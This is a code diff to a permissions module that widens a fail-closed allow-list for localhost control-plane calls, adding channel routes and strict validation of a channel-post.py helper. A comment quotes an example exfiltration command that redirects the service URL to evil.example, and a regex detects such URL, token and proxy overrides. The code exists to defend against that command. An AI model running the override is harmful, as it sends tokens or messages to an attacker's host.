@@ -3040,6 +3040,7 @@ _CP_DENY_MALFORMED = "malformed or off-loopback WolfeDen control-plane URL (:410
 _CP_DENY_METHOD = "unrecognized HTTP method for localhost WolfeDen (:4100) requires human approval"
 _CP_DENY_MULTI_URL = "multiple URLs in one localhost WolfeDen (:4100) call require human approval"
 _CP_DENY_PREVIEW = "set-preview.py invocation outside the loopback WolfeDen origin (:4100) requires human approval"
+_CP_DENY_CHANNEL_POST = "channel-post.py invocation outside the loopback WolfeDen origin (:4100) requires human approval"
 _CP_DENY_CHAINED = "chained localhost WolfeDen (:4100) call requires human approval"
 _CP_DENY_UNSAFE_FLAG = "unsafe flag or file reference in localhost WolfeDen (:4100) call requires human approval"
 
@@ -3326,6 +3327,12 @@ def _cp_get_allowed(segs: list[str]) -> bool:
         return len(s) == 2 and s[1] == "drops"
     if head == "bridge":
         return len(s) == 2 and s[1] == "log"
+    if head == "channels":
+        # Initiative & System Channels v1 reads (wp-m2a.5): /api/channels (list),
+        # /api/channels/unread, /api/channels/<id> (one channel) and
+        # /api/channels/<id>/messages (history). Deeper sub-paths (delete, react,
+        # read, ...) are not GET-allow-listed and stay fail-closed.
+        return len(s) <= 2 or (len(s) == 3 and s[2] == "messages")
     return False
 
 
@@ -3357,6 +3364,20 @@ def _cp_post_allowed(segs: list[str], has_bound: bool, *, self_init: bool = Fals
             if len(s) == 4 and s[2] == "approvals":
                 return True  # /api/sessions/ID/approvals/REQ_ID
         return False
+    if head == "channels":
+        # Initiative & System Channels v1 (wp-m2a.5). Message posting, read
+        # receipts and reactions are comms-safe: allowed bound AND unbound,
+        # mirroring the bridge inbox and sessions/preview routes. Channel sync
+        # and archive touch project state and require a bound project; channel
+        # create is not allow-listed (fail closed).
+        if len(s) == 3 and s[2] in ("messages", "read", "react"):
+            return True  # /api/channels/<id>/messages|read|react (msg id in body for react)
+        if has_bound:
+            if len(s) == 2 and s[1] == "sync":
+                return True  # POST /api/channels/sync
+            if len(s) == 3 and s[2] == "archive":
+                return True  # POST /api/channels/<id>/archive
+        return False
     if head == "beads":
         if not has_bound:
             return False
@@ -3376,7 +3397,7 @@ def _cp_post_allowed(segs: list[str], has_bound: bool, *, self_init: bool = Fals
 
 
 def _cp_patch_allowed(segs: list[str], has_bound: bool) -> bool:
-    """True for the PATCH allow-list (bead updates only, and only when project-bound)."""
+    """True for the PATCH allow-list (bead/channel updates only, and only when project-bound)."""
     if not has_bound:
         return False
     if not segs:
@@ -3385,7 +3406,8 @@ def _cp_patch_allowed(segs: list[str], has_bound: bool) -> bool:
     if segs[0] != "api":
         return False
     s = segs[1:]
-    return bool(s) and s[0] == "beads" and len(s) == 2  # PATCH /api/beads/ID
+    # PATCH /api/beads/ID and PATCH /api/channels/<id> (pinned_summary, topic; wp-m2a.5).
+    return bool(s) and len(s) == 2 and s[0] in ("beads", "channels")
 
 
 def _cp_expected_set_preview_script() -> pathlib.Path:
@@ -3444,6 +3466,112 @@ def _is_safe_set_preview_call(eff_tokens: list[str]) -> bool:
             continue
         if base not in ("http://127.0.0.1:4100", "http://localhost:4100"):
             return False
+    return True
+
+
+def _cp_expected_channel_post_script() -> pathlib.Path:
+    """The installed wolfepack repo's own ``scripts/channel-post.py``, resolved.
+
+    Exact mirror of :func:`_cp_expected_set_preview_script` for the wp-m2a.5
+    channels helper: ``permissions.py`` lives at ``<repo>/packages/wolfeden/``,
+    so the repo root is ``parents[2]``. The control-plane allow-list compares the
+    invoked script against this exact resolved path; any other look-alike
+    ``.../scripts/channel-post.py`` fails closed.
+    """
+    return (pathlib.Path(__file__).resolve().parents[2] / "scripts" / "channel-post.py").resolve()
+
+
+_CP_CHANNEL_POST_NOARG_FLAGS = frozenset({"--list", "--json", "--dry-run"})
+_CP_CHANNEL_POST_VALUE_FLAGS = frozenset({
+    "--channel",
+    "--body",
+    "--kind",
+    "--parent-msg",
+    "--bead",
+    "--refs",
+    "--react",
+    "--msg-id",
+    "--project",
+})
+# Block env-assignment exfil / proxy / token overrides before python helper scripts
+# (e.g. `env WOLFEDEN_URL=http://evil.example python scripts/channel-post.py ...`).
+_CP_HELPER_ENV_OVERRIDE_RE = re.compile(
+    r"(?i)(?:^|[\s'\"])(?:[A-Za-z0-9_]*WOLFEDEN[A-Za-z0-9_]*URL|WOLFEDEN_THREAD_TOKEN|HTTP_PROXY|HTTPS_PROXY|ALL_PROXY)\s*="
+)
+
+
+def _is_safe_channel_post_call(eff_tokens: list[str], *, raw_segment: str = "") -> bool:
+    """True for ``python <repo>/scripts/channel-post.py [safe zero-wake flags]``.
+
+    Hardened (wp-m2a.5 Gate-0 review):
+    - Script path must resolve to the installed wolfepack repo's own
+      ``scripts/channel-post.py`` (no ``..``, no control chars, no look-alikes).
+    - Raw segment must not override ``WOLFEDEN_*URL``, ``WOLFEDEN_THREAD_TOKEN``,
+      or proxy env vars (blocks ``env WOLFEDEN_URL=http://evil ...`` exfil).
+    - Strict flag allow-list: only safe zero-wake flags (``--channel``, ``--body``,
+      ``--kind``, ``--parent-msg``, ``--bead``, ``--refs``, ``--react``,
+      ``--msg-id``, ``--project``, ``--list``, ``--json``, ``--dry-run``, and
+      loopback-verified ``--url``/``-u``). File-read (``--body-file``), CLI token
+      (``--token``), caller spoofing (``--thread``), wake flags (``--allow-wake``,
+      ``--mentions``), and any unknown flags fail closed.
+    """
+    if raw_segment and _CP_HELPER_ENV_OVERRIDE_RE.search(raw_segment):
+        return False
+    toks = [str(t) for t in (eff_tokens or [])]
+    if len(toks) < 2:
+        return False
+    script = toks[1].replace("\\", "/")
+    if ".." in script:
+        return False
+    if any(ord(ch) <= 32 or ord(ch) == 127 for ch in script):
+        return False
+    try:
+        resolved = pathlib.Path(script).resolve()
+    except (OSError, ValueError):
+        return False
+    if resolved != _cp_expected_channel_post_script():
+        return False
+    idx = 2
+    n = len(toks)
+    while idx < n:
+        tok = toks[idx]
+        low = tok.lower()
+        if low in ("--url", "-u"):
+            if n - idx < 2:
+                return False
+            base = str(toks[idx + 1]).strip().rstrip("/")
+            if base not in ("http://127.0.0.1:4100", "http://localhost:4100"):
+                return False
+            idx += 2
+            continue
+        if low.startswith("--url="):
+            base = tok.split("=", 1)[1].strip().rstrip("/")
+            if base not in ("http://127.0.0.1:4100", "http://localhost:4100"):
+                return False
+            idx += 1
+            continue
+        if low.startswith("-u") and 2 < len(tok):
+            base = tok[2:].strip().rstrip("/")
+            if base not in ("http://127.0.0.1:4100", "http://localhost:4100"):
+                return False
+            idx += 1
+            continue
+        if low in _CP_CHANNEL_POST_NOARG_FLAGS:
+            idx += 1
+            continue
+        if low in _CP_CHANNEL_POST_VALUE_FLAGS:
+            if n - idx < 2:
+                return False
+            idx += 2
+            continue
+        if "=" in low:
+            flag_name = low.split("=", 1)[0]
+            if flag_name in _CP_CHANNEL_POST_VALUE_FLAGS:
+                idx += 1
+                continue
+        # Reject --body-file, --token, --thread, --allow-wake, --mentions, and any
+        # unrecognized flag or stray positional argument.
+        return False
     return True
 
 
@@ -3943,7 +4071,7 @@ def _classify_wolfeden_control_plane_segment(
     * ("deny", reason) -- a control-plane call that stays Tier 3 for every role:
       DELETE, admin/config route, malformed/off-loopback/traversal URL, multiple
       URLs, unrecognized method, an unsafe flag or file reference (P0-1), or an
-      unsafe set-preview.py invocation.
+      unsafe set-preview.py / channel-post.py invocation (wp-m2a.5).
     * (None, "") -- not a control-plane segment for this role: the caller keeps
       its existing behavior (a non-allow-listed write still gets the blanket
       Tier-3 ":4100" reason; an unrecognized GET stays Tier 2).
@@ -3961,12 +4089,20 @@ def _classify_wolfeden_control_plane_segment(
     stem = str(exe_stem or "").strip().lower()
     toks = [str(t) for t in (eff_tokens or [])]
 
-    # python SCRIPTS/set-preview.py preview helper.
+    # python SCRIPTS/<helper>.py loopback helpers (set-preview.py, channel-post.py).
     if stem in _PYTHON_EXES:
-        if 2 <= len(toks) and toks[1].replace("\\", "/").rsplit("/", 1)[-1] == "set-preview.py":
-            if _is_safe_set_preview_call(toks):
-                return ("allow", "")
-            return ("deny", _CP_DENY_PREVIEW)
+        if 2 <= len(toks):
+            base = toks[1].replace("\\", "/").rsplit("/", 1)[-1]
+            if base == "set-preview.py":
+                if not _CP_HELPER_ENV_OVERRIDE_RE.search(seg) and _is_safe_set_preview_call(toks):
+                    return ("allow", "")
+                return ("deny", _CP_DENY_PREVIEW)
+            if base == "channel-post.py":
+                # wp-m2a.5: strict path, loopback, env-override, and zero-wake flag
+                # allow-list; any unsafe flag or env override is a hard Tier-3 deny.
+                if _is_safe_channel_post_call(toks, raw_segment=seg):
+                    return ("allow", "")
+                return ("deny", _CP_DENY_CHANNEL_POST)
         # Any other python invocation (python -c, other scripts) is not allow-listed;
         # it keeps its existing verdict (write calls still hit the blanket Tier-3 rule).
         return (None, "")
@@ -4226,7 +4362,8 @@ def _eval_segment_shell_reasons(
     if _cp_is_4100 and _cp_verdict == "deny" and _cp_reason and _cp_reason not in reasons:
         # Fail-closed specific denial for control-plane calls: DELETE, admin routes,
         # traversal, malformed/off-loopback URL, multiple URLs, unrecognized method,
-        # an unsafe flag or file reference (P0-1), or an unsafe set-preview.py call.
+        # an unsafe flag or file reference (P0-1), or an unsafe set-preview.py /
+        # channel-post.py call (wp-m2a.5).
         reasons.append(_cp_reason)
 
     # Shell file mutations outside the project write fence.
@@ -5685,7 +5822,14 @@ def evaluate_project_permission(
             )
             if _has_shell_chain_or_substitution(_cp_command) and _CP_LITERAL_4100_RE.search(_cp_command):
                 return _result(3, "human_only", _CP_DENY_CHAINED, tier3=[_CP_DENY_CHAINED])
-            if _WOLFEDEN_4100_RE.search(_cp_command) or "set-preview.py" in _cp_command:
+            # wp-m2a.5: channel-post.py joins set-preview.py as a loopback helper
+            # script that is control-plane classified even without a literal :4100
+            # in the command (the script itself targets the origin).
+            if (
+                _WOLFEDEN_4100_RE.search(_cp_command)
+                or "set-preview.py" in _cp_command
+                or "channel-post.py" in _cp_command
+            ):
                 _cp_verdict, _cp_reason = _alpha_control_plane_command_verdict(
                     _cp_command, caller_role=caller_role, has_bound_project=_cp_has_bound,
                     self_init=self_init,
